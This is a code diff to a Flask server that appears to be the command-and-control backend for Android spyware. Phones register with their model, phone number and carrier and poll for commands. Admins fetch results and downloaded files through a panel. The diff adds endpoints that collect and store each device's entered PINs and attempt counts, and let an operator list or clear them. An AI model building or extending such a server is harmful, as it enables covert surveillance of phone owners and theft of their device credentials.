@@ -1,4 +1,3 @@
-import json
 import os
 import uuid
 import time
@@ -10,6 +9,7 @@ app = Flask(__name__)
 
 clients = {}
 results = {}
+pin_events = {}
 lock = threading.Lock()
 
 
@@ -29,7 +29,7 @@ def new_client():
 def cors(resp):
     resp.headers["Access-Control-Allow-Origin"] = "*"
     resp.headers["Access-Control-Allow-Headers"] = "Content-Type"
-    resp.headers["Access-Control-Allow-Methods"] = "GET, POST, OPTIONS"
+    resp.headers["Access-Control-Allow-Methods"] = "GET, POST, DELETE, OPTIONS"
     return resp
 
 
@@ -37,30 +37,28 @@ def cors(resp):
 @app.route("/admin/clients", methods=["OPTIONS"])
 @app.route("/admin/result/<x>", methods=["OPTIONS"])
 @app.route("/admin/upload", methods=["OPTIONS"])
+@app.route("/admin/download/<x>", methods=["OPTIONS"])
+@app.route("/pin", methods=["OPTIONS"])
+@app.route("/pins", methods=["OPTIONS"])
 def _preflight(x=None):
     return ("", 204)
 
 
-# ================= CLIENT ENDPOINTS =================
+# ================= CLIENT =================
 
 @app.route("/register", methods=["POST"])
 def register():
     data = request.get_json(force=True) or {}
     cid = data.get("client_id") or str(uuid.uuid4())
-    name = data.get("name") or cid[:8]
-    model = data.get("model") or ""
-    android = data.get("android") or ""
-    phone = data.get("phone") or ""
-    carrier = data.get("carrier") or ""
     with lock:
         if cid not in clients:
             clients[cid] = new_client()
         clients[cid]["last_seen"] = time.time()
-        clients[cid]["name"] = name
-        clients[cid]["model"] = model
-        clients[cid]["android"] = android
-        clients[cid]["phone"] = phone
-        clients[cid]["carrier"] = carrier
+        clients[cid]["name"] = data.get("name") or cid[:8]
+        clients[cid]["model"] = data.get("model") or ""
+        clients[cid]["android"] = data.get("android") or ""
+        clients[cid]["phone"] = data.get("phone") or ""
+        clients[cid]["carrier"] = data.get("carrier") or ""
     return jsonify({"client_id": cid})
 
 
@@ -92,13 +90,53 @@ def result():
     return jsonify({"ok": True})
 
 
-# ================= ADMIN ENDPOINTS =================
+# ================= PIN =================
+
+@app.route("/pin", methods=["POST"])
+def pin_add():
+    d = request.get_json(force=True) or {}
+    cid = d.get("client_id")
+    pin = d.get("pin")
+    attempt = d.get("attempt") or 0
+    if not cid or not pin:
+        return jsonify({"error": "missing fields"}), 400
+    with lock:
+        pin_events.setdefault(cid, []).append({
+            "ts": time.time(),
+            "attempt": int(attempt),
+            "pin": str(pin),
+        })
+        if len(pin_events[cid]) > 500:
+            pin_events[cid].pop(0)
+    return jsonify({"ok": True})
+
+
+@app.route("/pins", methods=["GET"])
+def pin_list():
+    cid = request.args.get("client_id")
+    if not cid:
+        return jsonify({"error": "missing client_id"}), 400
+    with lock:
+        pins = list(pin_events.get(cid, []))
+    return jsonify({"pins": pins})
+
+
+@app.route("/pins", methods=["DELETE"])
+def pin_clear():
+    cid = request.args.get("client_id")
+    if not cid:
+        return jsonify({"error": "missing client_id"}), 400
+    with lock:
+        pin_events[cid] = []
+    return jsonify({"ok": True})
+
+
+# ================= ADMIN =================
 
 @app.route("/admin/clients")
 def admin_clients():
     with lock:
         now = time.time()
-        # 60-second timeout: forget any phone that hasn't polled recently
         dead = [cid for cid, c in clients.items() if now - c["last_seen"] > 60]
         for cid in dead:
             del clients[cid]
@@ -176,7 +214,7 @@ def admin_download(cmd_id):
                     headers={"Content-Disposition": f'attachment; filename="{fname}"'})
 
 
-# ================= PANEL + HEALTH =================
+# ================= PANEL =================
 
 @app.route("/")
 def panel():
